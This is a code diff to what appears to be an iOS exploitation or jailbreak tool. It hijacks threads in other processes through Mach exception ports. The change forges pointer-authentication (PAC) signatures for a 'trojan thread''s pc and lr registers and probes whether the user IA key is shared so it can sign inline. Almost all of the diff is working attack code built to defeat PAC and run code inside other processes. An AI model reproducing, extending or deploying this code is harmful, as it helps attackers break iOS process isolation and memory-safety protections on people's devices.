@@ -1077,6 +1077,9 @@ bool set_exception_port_on_thread(mach_port_t exceptionPort, uint64_t currThread
     return success;
 }
 
+int g_RC_inlineSign = 0;   // 1 = sign with the inline pacia (shared user IA key)
+int g_RC_plainDisc  = 0;   // 1 = plain "pc"/"lr" discriminator, 0 = blended
+
 void sign_state(uint64_t signingThread, arm_thread_state64_internal *state, uint64_t pc, uint64_t lr)
 {
     reap_dead_port_names_if_needed("sign_state");
@@ -1084,21 +1087,27 @@ void sign_state(uint64_t signingThread, arm_thread_state64_internal *state, uint
     if(gIsPACSupported) {
         uint64_t diver = 0;
         diver = (uint64_t)state->__flags & __DARWIN_ARM_THREAD_STATE64_USER_DIVERSIFIER_MASK;
-        uint64_t discPC = ptrauth_blend_discriminator_wrapper(diver, ptrauth_string_discriminator_special("pc"));
-        uint64_t discLR = ptrauth_blend_discriminator_wrapper(diver, ptrauth_string_discriminator_special("lr"));
+        uint64_t discPC = g_RC_plainDisc
+            ? ptrauth_string_discriminator_special("pc")
+            : ptrauth_blend_discriminator_wrapper(diver, ptrauth_string_discriminator_special("pc"));
+        uint64_t discLR = g_RC_plainDisc
+            ? ptrauth_string_discriminator_special("lr")
+            : ptrauth_blend_discriminator_wrapper(diver, ptrauth_string_discriminator_special("lr"));
 
         if (pc) {
             uint32_t flags = state->__flags;
             flags &= ~__DARWIN_ARM_THREAD_STATE64_FLAGS_KERNEL_SIGNED_PC;
             state->__flags = flags;
-            state->__pc = remote_pac(signingThread, pc, discPC);
+            state->__pc = g_RC_inlineSign ? pacia(pc, discPC)
+                                          : remote_pac(signingThread, pc, discPC);
         }
         if (lr) {
             uint32_t flags = state->__flags;
             flags &= ~(__DARWIN_ARM_THREAD_STATE64_FLAGS_KERNEL_SIGNED_LR |
                        __DARWIN_ARM_THREAD_STATE64_FLAGS_IB_SIGNED_LR);
             state->__flags = flags;
-            state->__lr = remote_pac(signingThread, lr, discLR);
+            state->__lr = g_RC_inlineSign ? pacia(lr, discLR)
+                                          : remote_pac(signingThread, lr, discLR);
         }
         return;
     }
@@ -2055,21 +2064,40 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     if (gBlackSwordIOSBelow17 && gIsPACSupported && exc.threadState.__pc) {
         uint64_t realPc = native_strip(exc.threadState.__pc);
         uint64_t diver = (uint64_t)exc.threadState.__flags & __DARWIN_ARM_THREAD_STATE64_USER_DIVERSIFIER_MASK;
-        uint64_t sigPlain = remote_pac(g_RC_trojanThreadAddr, realPc,
-                                       ptrauth_string_discriminator_special("pc"));
-        uint64_t sigBlend = remote_pac(g_RC_trojanThreadAddr, realPc,
-                                       ptrauth_blend_discriminator_wrapper(diver,
-                                           ptrauth_string_discriminator_special("pc")));
-        bool keyOk = (sigPlain == exc.threadState.__pc) || (sigBlend == exc.threadState.__pc);
-        printf("[rc16] PAC calibrate thread=0x%llx pc=0x%llx kernel=0x%llx plain=0x%llx blend=0x%llx match=%d flags=0x%x\n",
-               g_RC_trojanThreadAddr, realPc, (uint64_t)exc.threadState.__pc,
-               sigPlain, sigBlend, keyOk, exc.threadState.__flags);
+        uint64_t discP = ptrauth_string_discriminator_special("pc");
+        uint64_t discB = ptrauth_blend_discriminator_wrapper(diver, discP);
+        uint64_t sigPlain = remote_pac(g_RC_trojanThreadAddr, realPc, discP);
+        uint64_t sigBlend = remote_pac(g_RC_trojanThreadAddr, realPc, discB);
+        // Also test the inline pacia in the *current* (BlackSword) thread. If
+        // this reproduces the kernel's signature, the user IA key is shared and
+        // we can sign directly without the local-thread key-copy gymnastics.
+        uint64_t inlPlain = pacia(realPc, discP);
+        uint64_t inlBlend = pacia(realPc, discB);
+        uint64_t kern = (uint64_t)exc.threadState.__pc;
+        bool keyOk = (sigPlain == kern) || (sigBlend == kern) ||
+                     (inlPlain == kern) || (inlBlend == kern);
+        printf("[rc16] PAC calibrate thread=0x%llx pc=0x%llx kernel=0x%llx plain=0x%llx blend=0x%llx inlPlain=0x%llx inlBlend=0x%llx match=%d flags=0x%x\n",
+               g_RC_trojanThreadAddr, realPc, kern, sigPlain, sigBlend,
+               inlPlain, inlBlend, keyOk, exc.threadState.__flags);
         if (!keyOk) {
             printf("[rc16] PAC key mismatch — resuming original state, not touching the thread (no crash)\n");
             reply_with_state(&exc, &exc.threadState);
             remote_call_note_init_failure(RemoteCallInitFailureOther, targetPid);
             abandon_remote_call();
             return -1;
+        }
+        // Key matches the kernel. If the inline pacia reproduces it, the user IA
+        // key is shared and we can sign directly (no local-thread key copy).
+        // The exception-reply set_state path blends the diversifier, so keep the
+        // blended discriminator for the actual signing.
+        if (inlPlain == kern || inlBlend == kern) {
+            g_RC_inlineSign = 1;
+            g_RC_plainDisc = 0;
+            printf("[rc16] PAC signer=inline — proceeding\n");
+        } else {
+            g_RC_inlineSign = 0;
+            g_RC_plainDisc = 0;
+            printf("[rc16] PAC signer=remote_pac — proceeding\n");
         }
     }
 
